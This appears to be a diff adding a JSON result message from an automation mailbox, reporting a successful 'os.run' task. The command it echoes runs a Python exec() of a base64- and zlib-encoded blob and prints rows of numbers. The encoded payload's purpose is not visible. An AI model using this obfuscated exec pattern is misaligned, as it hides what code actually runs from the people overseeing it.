@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-sync-v3-verify-004",
+  "replyTo": "task-20261202-ig-dgx-sync-v3-verify-004",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T11:21:56.520785+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNpFkMFKxDAQhu99itzShbSbtI1bCvXiTRBBBA8ikm2TEtimYZKu7ts7I4KHfJN/Zv4hGb/GDTJL+znCNtmUCjfyh+H46MOeqic7e3M0YIOp/FLNy3eVbmGqrm3lfDCXeo0dL2br2NmEucyHoWAw/g+rYQ/lO3dujXbhgldXhAXYgERKXKQMaEPhuXAYHJjVpoH61K/BISfY4qhkLwfVyYGopUiTudixOcmh1cJtsJo8LmBu5CITmK+rn+2G1+ijHRT/EJOJeQf7ue057nl8hd0e6pRn1Phwi7WAq1hLxXAgOzMfGDCPv7tXJ3koKJkpWcpai6aWQmPs8SgSShNOVPqttygb6miopVWEDnNtj+gU4Y7Q173Q5NANQdcd7TGCD7nkL89vXGTxt99D8QNUAXyJ')).decode())\nROW 0.5 455\nROW 2.0 737\nROW 5.5 0\nROW 8.5 870\nROW 12.0 619\nROW 15.0 518\nROW 17.5 383\nROW 20.5 288\nROW 23.0 246\nROW 25.5 55\nROW 28.5 880\nROW 31.5 12\nROW 34.0 728\nROW 38.0 892\nROW 41.0 12\nROW 46.0 194\nROW 48.8 440\nROW 50.5 454\nROW 52.5 643\nROW 55.4 0\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-145156.log",
+    "duration_ms": 11273,
+    "success": true
+  }
+}
